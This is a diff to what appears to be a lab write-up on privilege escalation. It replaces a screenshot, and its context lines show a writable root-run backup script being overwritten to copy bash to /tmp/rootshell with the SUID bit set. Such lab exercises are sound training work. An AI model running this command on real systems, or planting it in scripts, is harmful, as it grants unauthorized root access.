@@ -54,7 +54,11 @@ cat /opt/lab/bin/backup.sh
 
 
 Before waiting 5 min:
-<img width="1586" height="712" alt="image" src="https://github.com/user-attachments/assets/adc7ec8a-ae86-4eb1-88a8-a2f67d436a50" />
+
+<img width="1649" height="677" alt="image" src="https://github.com/user-attachments/assets/2d3d4d5c-65b2-4f9f-81a4-2832517fc7e7" />
+
+
+
 echo '#!/bin/bash' > /opt/lab/bin/backup.sh
 echo 'cp /bin/bash /tmp/rootshell; chmod u+s /tmp/rootshell' >> /opt/lab/bin/backup.sh
 
